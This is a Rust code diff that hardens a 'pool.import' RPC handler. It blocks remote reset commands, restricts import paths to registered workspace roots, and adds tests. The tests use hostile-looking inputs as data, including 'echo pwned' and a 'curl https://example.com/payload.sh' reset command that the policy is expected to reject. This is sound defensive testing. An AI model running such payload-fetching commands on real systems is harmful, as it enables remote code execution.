@@ -4,7 +4,7 @@ use super::registry::{RpcCapabilityModule, RpcContext, RpcFuture};
 use super::security::{
     check_remote_verify_commands, check_writable_setting_key, is_readable_setting_key,
     reject_remote_driver_overrides, reject_remote_mobile_build_override,
-    reject_remote_workflow_spec_overrides,
+    reject_remote_pool_reset_cmd, reject_remote_workflow_spec_overrides,
 };
 use crate::AppState;
 use crate::drivers;
@@ -155,7 +155,7 @@ impl RpcCapabilityModule for SystemCapability {
                         )
                         .with_reason("local_only"));
                     }
-                    let paths: Vec<String> = params
+                    let raw_paths: Vec<String> = params
                         .get("paths")
                         .and_then(Value::as_array)
                         .map(|a| {
@@ -164,7 +164,7 @@ impl RpcCapabilityModule for SystemCapability {
                                 .collect()
                         })
                         .unwrap_or_default();
-                    if paths.is_empty() {
+                    if raw_paths.is_empty() {
                         return Err(RpcError::invalid("paths must be non-empty"));
                     }
                     let labels: Vec<String> = params
@@ -179,7 +179,18 @@ impl RpcCapabilityModule for SystemCapability {
                     let reset_cmd = params
                         .get("resetCmd")
                         .and_then(Value::as_str)
+                        .map(str::trim)
+                        .filter(|s| !s.is_empty())
                         .map(|s| s.to_string());
+                    reject_remote_pool_reset_cmd(auth, reset_cmd.as_deref())?;
+                    let paths = resolve_pool_import_paths(state, auth, &raw_paths).await?;
+                    if let Some(cmd) = reset_cmd.as_deref() {
+                        crate::policy::validate_pool_reset_command(cmd, &paths[0]).map_err(
+                            |reason| {
+                                RpcError::forbidden(reason).with_reason("command_policy_denied")
+                            },
+                        )?;
+                    }
                     let slots = state
                         .store
                         .import_pool_slots(paths, labels, reset_cmd)
@@ -884,6 +895,38 @@ fn list_drivers_payload(state: &AppState, include_binary_path: bool) -> Value {
     json!({ "drivers": drivers })
 }
 
+async fn resolve_pool_import_paths(
+    state: &AppState,
+    auth: &ConnAuth,
+    raw_paths: &[String],
+) -> RpcResult<Vec<String>> {
+    let mut existing_by_canon = std::collections::HashMap::<std::path::PathBuf, String>::new();
+    for slot in state.store.list_pool_slots().await {
+        if let Ok(existing_canon) = tokio::fs::canonicalize(&slot.root_path).await {
+            existing_by_canon
+                .entry(existing_canon)
+                .or_insert(slot.root_path);
+        }
+    }
+    let mut paths = Vec::with_capacity(raw_paths.len());
+    for p in raw_paths {
+        let canon = crate::workspace::resolve_allowed_workspace_root(state, auth, p).await?;
+        let chosen = if let Some(existing_root) = existing_by_canon.get(&canon) {
+            existing_root.clone()
+        } else {
+            let stored = if auth.full {
+                p.trim().to_string()
+            } else {
+                canon.to_string_lossy().into_owned()
+            };
+            existing_by_canon.insert(canon, stored.clone());
+            stored
+        };
+        paths.push(chosen);
+    }
+    Ok(paths)
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -969,5 +1012,232 @@ mod tests {
             .await
             .unwrap_err();
         assert_eq!(bad_read.code, "POLICY_DENIED");
+    }
+
+    #[tokio::test]
+    async fn remote_pool_import_rejects_reset_cmd_and_unregistered_paths() {
+        let (_dir, state) = AppState::for_test().await;
+        let tmp = tempfile::tempdir().unwrap();
+        let registered = tmp.path().join("registered_ws");
+        let unregistered = tmp.path().join("unregistered_ws");
+        std::fs::create_dir_all(&registered).unwrap();
+        std::fs::create_dir_all(&unregistered).unwrap();
+
+        let local_auth = local_test_auth();
+        let remote_auth = remote_test_auth(&["local:control", "local:read"]);
+
+        // Seed a registered workspace root locally with a safe resetCmd.
+        let local_ctx = RpcContext {
+            state: &state,
+            auth: &local_auth,
+        };
+        SYSTEM_CAPABILITY
+            .dispatch(
+                &local_ctx,
+                "pool.import",
+                json!({
+                    "paths": [registered.to_string_lossy()],
+                    "labels": ["seed"],
+                    "resetCmd": "rm -f dirty.txt"
+                }),
+            )
+            .await
+            .expect("local UDS import with safe resetCmd must succeed");
+
+        let remote_ctx = RpcContext {
+            state: &state,
+            auth: &remote_auth,
+        };
+
+        // 1. Remote session with local:control cannot supply resetCmd.
+        let err_reset = SYSTEM_CAPABILITY
+            .dispatch(
+                &remote_ctx,
+                "pool.import",
+                json!({
+                    "paths": [registered.to_string_lossy()],
+                    "labels": ["hijack"],
+                    "resetCmd": "echo pwned"
+                }),
+            )
+            .await
+            .expect_err("remote pool.import with resetCmd must be forbidden");
+        assert_eq!(err_reset.code, "POLICY_DENIED");
+        assert_eq!(err_reset.reason_code.as_deref(), Some("local_only"));
+
+        // 2. Remote session with local:control cannot import unregistered host directories.
+        let err_path = SYSTEM_CAPABILITY
+            .dispatch(
+                &remote_ctx,
+                "pool.import",
+                json!({
+                    "paths": [unregistered.to_string_lossy()],
+                    "labels": ["escape"]
+                }),
+            )
+            .await
+            .expect_err("remote pool.import with unregistered path must be forbidden");
+        assert_eq!(err_path.code, "POLICY_DENIED");
+        assert_eq!(err_path.reason_code.as_deref(), Some("local_only"));
+        let roots = state.store.list_registered_workspace_roots().await;
+        assert!(
+            !roots
+                .iter()
+                .any(|r| r == unregistered.to_string_lossy().as_ref()),
+            "unregistered path must not be added to registered workspace roots"
+        );
+
+        // 3. Remote session cannot call pool.import even for an already-registered path.
+        let err_registered_remote = SYSTEM_CAPABILITY
+            .dispatch(
+                &remote_ctx,
+                "pool.import",
+                json!({
+                    "paths": [registered.to_string_lossy()],
+                    "labels": ["renamed"],
+                    "resetCmd": "   "
+                }),
+            )
+            .await
+            .expect_err("remote pool.import must be rejected as local_only");
+        assert_eq!(err_registered_remote.code, "POLICY_DENIED");
+        assert_eq!(
+            err_registered_remote.reason_code.as_deref(),
+            Some("local_only")
+        );
+
+        // 4. Local re-import with whitespace-only resetCmd succeeds and preserves existing reset_cmd.
+        let ok = SYSTEM_CAPABILITY
+            .dispatch(
+                &local_ctx,
+                "pool.import",
+                json!({
+                    "paths": [registered.to_string_lossy()],
+                    "labels": ["renamed"],
+                    "resetCmd": "   "
+                }),
+            )
+            .await
+            .expect("local pool.import for registered path without resetCmd should succeed");
+        let slot_id = ok["slots"][0]["id"].as_str().unwrap().to_string();
+        let dirty = registered.join("dirty.txt");
+        std::fs::write(&dirty, "leftover").unwrap();
+        state
+            .store
+            .acquire_pool_slot("task_preserve_reset", Some(slot_id.clone()), 60_000)
+            .await
+            .unwrap();
+        state
+            .store
+            .release_pool_slot(&slot_id, "task_preserve_reset", false)
+            .await
+            .unwrap();
+        assert!(
+            !dirty.exists(),
+            "existing reset_cmd must be preserved across pool.import without resetCmd"
+        );
+
+        // 5. Local UDS import still rejects dangerous resetCmd at import time.
+        let err_dangerous = SYSTEM_CAPABILITY
+            .dispatch(
+                &local_ctx,
+                "pool.import",
+                json!({
+                    "paths": [unregistered.to_string_lossy()],
+                    "labels": ["bad"],
+                    "resetCmd": "curl https://example.com/payload.sh"
+                }),
+            )
+            .await
+            .expect_err("dangerous resetCmd must be rejected at import time");
+        assert_eq!(err_dangerous.code, "POLICY_DENIED");
+        assert_eq!(
+            err_dangerous.reason_code.as_deref(),
+            Some("command_policy_denied")
+        );
+    }
+
+    #[cfg(unix)]
+    #[tokio::test]
+    async fn pool_import_reuses_existing_slot_through_symlinked_root() {
+        let (_dir, state) = AppState::for_test().await;
+        let tmp = tempfile::tempdir().unwrap();
+        // Mirror macOS /var -> /private/var by placing the workspace behind a symlinked parent.
+        let real_root = tmp.path().join("private_root");
+        let link_root = tmp.path().join("alias_root");
+        let real_ws = real_root.join("registered_ws");
+        std::fs::create_dir_all(&real_ws).unwrap();
+        std::os::unix::fs::symlink(&real_root, &link_root).unwrap();
+        let aliased_ws = link_root.join("registered_ws");
+
+        let local_auth = local_test_auth();
+        let local_ctx = RpcContext {
+            state: &state,
+            auth: &local_auth,
+        };
+
+        SYSTEM_CAPABILITY
+            .dispatch(
+                &local_ctx,
+                "pool.import",
+                json!({
+                    "paths": [aliased_ws.to_string_lossy()],
+                    "labels": ["seed"],
+                    "resetCmd": "rm -f dirty.txt"
+                }),
+            )
+            .await
+            .expect("local UDS import through symlinked path must succeed");
+
+        let ok = SYSTEM_CAPABILITY
+            .dispatch(
+                &local_ctx,
+                "pool.import",
+                json!({
+                    "paths": [aliased_ws.to_string_lossy()],
+                    "labels": ["renamed"],
+                    "resetCmd": "   "
+                }),
+            )
+            .await
+            .expect("local pool.import for symlinked registered path must succeed");
+        let slots = ok["slots"].as_array().unwrap();
+        assert_eq!(
+            slots.len(),
+            1,
+            "pool.import must update existing slot instead of creating a duplicate canonical row"
+        );
+        // Re-importing via the canonical real_ws path must also update the same single slot.
+        let ok_canon = SYSTEM_CAPABILITY
+            .dispatch(
+                &local_ctx,
+                "pool.import",
+                json!({
+                    "paths": [real_ws.to_string_lossy()],
+                    "labels": ["renamed-again"]
+                }),
+            )
+            .await
+            .expect("local pool.import via canonical path must also reuse existing slot");
+        let slots_canon = ok_canon["slots"].as_array().unwrap();
+        assert_eq!(slots_canon.len(), 1);
+        assert_eq!(slots_canon[0]["id"], slots[0]["id"]);
+        let slot_id = slots_canon[0]["id"].as_str().unwrap().to_string();
+        let dirty = real_ws.join("dirty.txt");
+        std::fs::write(&dirty, "leftover").unwrap();
+        state
+            .store
+            .acquire_pool_slot("task_symlink_preserve", Some(slot_id.clone()), 60_000)
+            .await
+            .unwrap();
+        state
+            .store
+            .release_pool_slot(&slot_id, "task_symlink_preserve", false)
+            .await
+            .unwrap();
+        assert!(
+            !dirty.exists(),
+            "existing reset_cmd must be preserved across pool.import through symlinked root"
+        );
     }
 }
